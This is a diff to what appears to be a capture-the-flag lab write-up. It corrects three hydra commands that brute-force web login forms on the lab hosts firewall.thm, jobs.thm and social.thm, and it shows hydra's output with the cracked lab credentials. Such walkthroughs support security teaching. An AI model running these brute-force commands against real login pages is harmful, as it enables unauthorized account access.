@@ -23,13 +23,13 @@ Try knowningly logging in with wrong credentials to discover the error response 
 Use all of this information in `hydra` to brute-force the password. 
 
 ```bash
-hydra -l admin -P /usr/share/wordlists/rockyou.txt firewall.thm -s 5001 http-post-form "/login:username=^USER^&password=^PASS^:Invalid credentials." -t 16
+hydra -l admin -P /usr/share/wordlists/rockyou.txt firewall.thm -s 5001 http-post-form "/login:username=^USER^&password=^PASS^:F=Invalid credentials." -t 16
 
 Hydra v9.5 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
 
 Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at
 [DATA] max 16 tasks per 1 server, overall 16 tasks, 14344398 login tries (l:1/p:14344398), ~896525 tries per task
-[DATA] attacking http-post-form://firewall.thm:5001/login:username=^USER^&password=^PASS^:Invalid credentials.
+[DATA] attacking http-post-form://firewall.thm:5001/login:username=^USER^&password=^PASS^:F=Invalid credentials.
 [5001][http-post-form] host: firewall.thm   login: admin   password: 12345
 1 of 1 target successfully completed, 1 valid password found
 Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at
@@ -60,13 +60,13 @@ Try knowningly logging in with wrong credentials to discover the error response 
 Use all of this information in `hydra` to brute-force the password. 
 
 ```bash
-hydra -l marco -P words.txt jobs.thm -s 5002 http-post-form "/login:username=^USER^&password=^PASS^:Invalid credentials." -t 16
+hydra -l marco -P words.txt jobs.thm -s 5002 http-post-form "/login:username=^USER^&password=^PASS^:F=Invalid credentials." -t 16
 
 Hydra v9.5 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
 
 Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at
 [DATA] max 16 tasks per 1 server, overall 16 tasks, 94 login tries (l:1/p:94), ~6 tries per task
-[DATA] attacking http-post-form://jobs.thm:5002/login:username=^USER^&password=^PASS^:Invalid credentials.
+[DATA] attacking http-post-form://jobs.thm:5002/login:username=^USER^&password=^PASS^:F=Invalid credentials.
 [5002][http-post-form] host: jobs.thm   login: marco   password: excellence
 1 of 1 target successfully completed, 1 valid password found
 Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at
@@ -145,13 +145,13 @@ Because we don't know Marco's social media username, we could use the wordlist g
 Use all of this information in `hydra` to brute-force the password. 
 
 ```bash
-hydra -l marco -P marco.txt social.thm -s 5003 http-post-form "/login:username=^USER^&password=^PASS^:Invalid credentials." -t 16
+hydra -l marco -P marco.txt social.thm -s 5003 http-post-form "/login:username=^USER^&password=^PASS^:F=Invalid credentials." -t 16
 
 Hydra v9.5 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
 
 Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at
 [DATA] max 16 tasks per 1 server, overall 16 tasks, 21060 login tries (l:1/p:21060), ~1317 tries per task
-[DATA] attacking http-post-form://social.thm:5003/login:username=^USER^&password=^PASS^:Invalid credentials.
+[DATA] attacking http-post-form://social.thm:5003/login:username=^USER^&password=^PASS^:F=Invalid credentials.
 [5003][http-post-form] host: social.thm   login: marco   password: Bianchi2495
 1 of 1 target successfully completed, 1 valid password found
 Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at
